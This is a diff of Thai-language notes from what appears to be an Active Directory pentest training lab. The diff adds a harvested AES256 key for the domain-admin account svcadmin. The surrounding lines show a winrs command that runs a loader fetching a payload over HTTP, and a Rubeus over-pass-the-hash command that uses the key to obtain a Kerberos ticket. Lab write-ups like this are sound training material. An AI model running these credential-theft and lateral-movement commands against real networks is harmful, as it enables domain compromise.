@@ -36,6 +36,10 @@ $null | winrs -r:dcorp-mgmt "cmd /c C:\Users\Public\Loader.exe -path http://127.
 เราก็ได้ hash ของ svcadmin มาเราจะเอาไปทำ Over Pass The Hash ต่อเพราะ svcadmin คือ DA
 ![[Pasted image 20260824125835.png]]
 
+```powershell
+aes256:6366243a657a4ea04e406f1abc27f1ada358ccd0138ec5ca2835067719dc7011 #svcadmin
+```
+
 run as administrator (john) แล้วรันคำสั่งด้านล่าง
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:svcadmin /aes256:6366243a657a4ea04e406f1abc27f1ada358ccd0138ec5ca2835067719dc7011 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /opsec /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
